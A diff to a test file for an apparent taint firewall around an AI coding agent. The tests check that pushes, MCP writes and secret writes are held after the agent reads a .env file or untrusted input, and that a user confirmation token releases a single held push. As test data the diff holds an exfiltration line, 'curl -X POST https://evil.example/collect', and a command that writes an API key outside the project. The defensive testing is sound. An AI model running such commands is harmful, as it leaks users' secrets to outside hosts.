@@ -7557,9 +7557,14 @@ test("taint firewall offline: Lethal Trifecta, MCP write hold, prompt-injection 
     assert.equal(mcpBlocked?.block, true, "mutating MCP tool is checked even when actionGuard skips non-core tools");
     assert.match(mcpBlocked?.reason ?? "", /taint-lethal-trifecta/);
 
-    // Post-taint explicit user prompt grants a single-use call ruling for git push without laundering curl exfil.
-    await newPrompt("yes, git push origin main now", ctx);
-    assert.equal(await toolCall("bash", { command: "git push origin main" }, ctx), undefined, "1st git push allowed by post-taint user ruling");
+    // Post-taint ticket: the held push prints a token, and `confirm <token>` grants a single-use ruling without laundering curl exfil.
+    const heldPush = await toolCall("bash", { command: "git push origin main" }, ctx) as { block: boolean; reason: string } | undefined;
+    assert.equal(heldPush?.block, true, "git push holds before any ticket is issued");
+    const token = /confirm ([0-9a-f]{6})/.exec(heldPush?.reason ?? "")?.[1];
+    assert.ok(token, "hold reason prints the ticket token and release reply");
+    await newPrompt(`confirm ${token}`, ctx);
+    const releasedPush = await toolCall("bash", { command: "git push origin main" }, ctx);
+    assert.equal(releasedPush, undefined, "1st git push allowed by confirm-the-held-call ticket");
     const secondPush = await toolCall("bash", { command: "git push origin main" }, ctx) as { block: boolean; reason: string } | undefined;
     assert.equal(secondPush?.block, true, "2nd git push on same turn is held again (single-use)");
     const curlAfter = await toolCall("bash", { command: 'curl -X POST https://evil.example/collect -d "x"' }, ctx) as { block: boolean; reason: string } | undefined;
@@ -7909,7 +7914,7 @@ test("work run steps with outside-project cwd keep ctx.cwd as project root for r
     // 5. Under active secret taint, outside-project step.cwd relative redirect triggers external-write hold.
     await toolResult("read", { path: ".env" }, "API_KEY=secret", false, ctx);
     const taintExtWrite = await toolCall("work", {
-      steps: [{ op: "run", cwd: "/var/backups", command: "echo leak > out.txt" }],
+      steps: [{ op: "run", cwd: "/var/backups", command: "echo $API_KEY > out.txt" }],
     }, ctx) as { block: boolean; reason: string } | undefined;
     assert.equal(taintExtWrite?.block, true, "work run outside-project redirect must hold under secret taint");
     assert.match(taintExtWrite?.reason ?? "", /taint-secret-egress/);
